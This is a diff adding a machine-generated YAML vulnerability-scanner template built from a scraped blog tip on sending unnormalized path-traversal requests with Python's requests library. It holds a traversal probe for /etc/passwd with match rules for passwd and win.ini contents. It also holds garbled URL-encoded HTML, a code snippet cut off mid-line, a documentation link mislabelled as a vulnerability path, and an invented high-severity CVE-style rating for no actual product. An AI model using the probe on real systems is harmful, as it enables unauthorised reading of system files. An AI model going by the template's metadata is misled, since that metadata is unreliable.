@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-19106'
+Name: 'python使用requests库进行raw请求'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/test/path/to/poc/../../../../././././../etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/en/latest/api/#requests.PreparedRequest'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】python使用requests库进行raw请求
+  
+  【复现要点（语料节选）】
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3Eses = requests.Session()%3Cbr%3E
+  url = 'http://httpbin.org/test/path/to/poc/../../../../././././../etc/passwd'%3C/p%3E
+  %3Cp%3Ereq = requests.Request('GET', url)%3Cbr%3E
+  prepared = ses.prepare_request(req)%3Cbr%3E
+  prepared.url = url%3Cbr%3E
+  response = ses.send(prepared)%3C/p%3E
+  %3Cp%3Eprint(req.url,"\n",response.status_code)%3Cbr%3E
+  %3C!-- raw HTML omitted --%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  <h1>python使用requests库进行raw请求</h1><div class="line-numbers my-3 article-content markdown">
+                      <h2>前言</h2>
+  <p>在写漏洞利用 EXP 的某些场景下，比如路径穿越，URL 中带有 <code>../</code> 或 <code>./</code> 这类特殊的 URL path， requests 库的会将 url path 解析后再请求，比如一个url如下<br>
+  <code>/path/to/../../../../../../../../../../../../etc/passwd</code><br>
+  解析后的实际请求url会变成 <code>/etc/passwd</code>，导致失去原本的测试意义。</p>
+  <h2>解决</h2>
+  <p>那如何在requests库中使用raw请求来进行原始请求呢？<br>
+  答案是使用 <code>requests.PreparedRequest</code> 函数来创建一个未经解析的请求，可以在发送到服务器之前进行进一步修改。</p>
+  <p>测试demo</p>
+  <pre><code class="language-python">import requests
+  ses = requests.Session()
+  url = 'http://httpbin.org/test/path/to/poc/../../../../././././../etc/passwd'
+  req = requests.Request('GET', url)
+  prepared = se
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-49197）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149197
+  https://github.com/Mr-xn/Re2Pcap
+  https://stackoverflow.com/questions/61337213/path-traversal-with-python-request
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: python使用requests库进行raw请求
+    Description: |
+      【语料描述】python使用requests库进行raw请求
+      
+      【复现要点（语料节选）】
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3Eses = requests.Session()%3Cbr%3E
+      url = 'http://httpbin.org/test/path/to/poc/../../../../././././../etc/passwd'%3C/p%3E
+      %3Cp%3Ereq = requests.Request('GET', url)%3Cbr%3E
+      prepared = ses.prepare_request(req)%3Cbr%3E
+      prepared.url = url%3Cbr%3E
+      response = ses.send(prepared)%3C/p%3E
+      %3Cp%3Eprint(req.url,"\n",response.status_code)%3Cbr%3E
+      %3C!-- raw HTML omitted --%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      <h1>python使用requests库进行raw请求</h1><div class="line-numbers my-3 article-content markdown">
+                          <h2>前言</h2>
+      <p>在写漏洞利用 EXP 的某些场景下，比如路径穿越，URL 中带有 <code>../</code> 或 <code>./</code> 这类特殊的 URL path， requests 库的会将 url path 解析后再请求，比如一个url如下<br>
+      <code>/path/to/../../../../../../../../../../../../etc/passwd</code><br>
+      解析后的实际请求url会变成 <code>/etc/passwd</code>，导致失去原本的测试意义。</p>
+      <h2>解决</h2>
+      <p>那如何在requests库中使用raw请求来进行原始请求呢？<br>
+      答案是使用 <code>requests.PreparedRequest</code> 函数来创建一个未经解析的请求，可以在发送到服务器之前进行进一步修改。</p>
+      <p>测试demo</p>
+      <pre><code class="language-python">import requests
+      ses = requests.Session()
+      url = 'http://httpbin.org/test/path/to/poc/../../../../././././../etc/passwd'
+      req = requests.Request('GET', url)
+      prepared = se
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-49197）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-49197)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-49197). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
